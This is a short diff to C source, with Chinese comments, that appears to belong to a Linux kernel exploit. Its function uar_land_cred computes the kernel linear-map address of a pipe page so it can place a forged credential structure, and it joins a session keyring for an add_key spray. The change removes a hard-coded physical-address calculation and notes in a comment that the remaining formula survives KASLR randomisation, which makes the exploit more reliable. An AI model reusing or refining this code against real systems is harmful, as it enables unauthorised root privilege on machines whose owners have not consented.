@@ -112,7 +112,7 @@ void uar_build_fake_cred(unsigned char *f, uint64_t slide)
 int uar_land_cred(void)
 {
     unsigned char payload[KEY_PAYLOAD_LEN];
-    uint64_t page, off, pfn_rel, phys, linear, fake_addr;
+    uint64_t page, off, pfn_rel, linear, fake_addr;
     unsigned made = 0;
     int last_err = 0;
 
@@ -136,13 +136,12 @@ int uar_land_cred(void)
         return -1;
     }
     pfn_rel = off / STRUCT_PAGE_SIZE;
-    phys = 0x40000000UL + (pfn_rel << 12); /* QEMU virt memstart=0x40000000 */
+    /* 该式含 memstart 抵消，KASLR 随机化 memstart_addr 时仍成立 */
     linear = QEMU_PAGE_OFFSET + (pfn_rel << 12);
     fake_addr = linear + UAR_FAKE_PAGE_OFF;
-    UAR_LOG("pipe page=%#llx delta_pfn=%#llx phys=%#llx linear=%#llx fake=%#llx",
+    UAR_LOG("pipe page=%#llx delta_pfn=%#llx linear=%#llx fake=%#llx",
             (unsigned long long)page, (unsigned long long)pfn_rel,
-            (unsigned long long)phys, (unsigned long long)linear,
-            (unsigned long long)fake_addr);
+            (unsigned long long)linear, (unsigned long long)fake_addr);
 
     /* session keyring 用于挂 add_key */
     if (syscall(SYS_keyctl, KEYCTL_JOIN_SESSION_KEYRING, "uar419") < 0)
